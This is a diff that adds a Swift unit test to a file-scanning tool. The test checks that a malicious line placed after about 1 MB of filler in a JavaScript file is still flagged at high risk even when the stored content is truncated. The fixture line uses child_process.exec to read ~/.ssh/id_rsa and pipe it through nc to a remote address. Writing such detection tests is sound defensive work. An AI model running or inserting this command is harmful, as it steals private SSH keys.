@@ -1988,6 +1988,17 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertTrue(report.nestedArchives.contains("a/fine.txt.xz"))
     }
 
+    func testALargeFlaggedFileKeepsOnlyTheStartButIsCheckedWhole() throws {
+        // 1 MB of filler, then a line that reads a private key and sends it away.
+        let filler = String(repeating: "// generated table\n", count: 55_000)
+        try write("lib/big.js", filler + "require('child_process').exec('cat ~/.ssh/id_rsa | nc 203.0.113.1 4444')\n")
+        let finding = try XCTUnwrap(try scan().findings.first { $0.relativePath == "lib/big.js" })
+        XCTAssertGreaterThanOrEqual(finding.risk, .high, "the line past the kept text was still checked")
+        XCTAssertTrue(finding.isTruncated)
+        XCTAssertLessThanOrEqual(finding.content.count, Finding.maxKeptContent)
+        XCTAssertEqual(finding.lines.count, finding.content.components(separatedBy: "\n").count)
+    }
+
     func testDecompressedFileNameComesFromTheOuterName() {
         XCTAssertEqual(SingleStream.innerName(of: URL(fileURLWithPath: "/x/THIRD-PARTY-LICENSES.md.gz")), "THIRD-PARTY-LICENSES.md")
         XCTAssertEqual(SingleStream.innerName(of: URL(fileURLWithPath: "/x/data.tgz")), "data.tar")
